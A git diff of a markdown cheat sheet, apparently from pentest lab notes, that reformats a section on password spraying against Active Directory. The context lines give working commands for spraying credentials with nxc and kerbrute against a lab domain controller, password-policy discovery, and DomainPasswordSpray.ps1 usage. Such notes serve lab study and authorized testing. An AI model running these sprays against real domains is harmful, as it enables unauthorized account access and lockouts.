@@ -28,15 +28,16 @@ nxc smb targets.txt -u domain_users.txt -p domain_pass.txt --continue-on-success
 kerbrute bruteuser -d inlanefreight.local --dc 172.16.5.5 valid_users.txt  Welcome1
 ```
 ## Windows
-- Password policy discovery
+Password policy discovery
 ```cmd
 net accounts
 ```
-- PowerView Password policy discovery
+(PowerView) Password policy discovery
 ```cmd
 Get-DomainPolicy
 ```
-- DomainPasswordSpray.ps1
+DomainPasswordSpray.ps1
+- Automatically generate userlist from AD and domain password policy (auto avoid account with one lock out attempt)
 ```powershell-session
 Import-Module .\DomainPasswordSpray.ps1
 Invoke-DomainPasswordSpray -Password Welcome1 -OutFile spray_success -ErrorAction SilentlyContinue
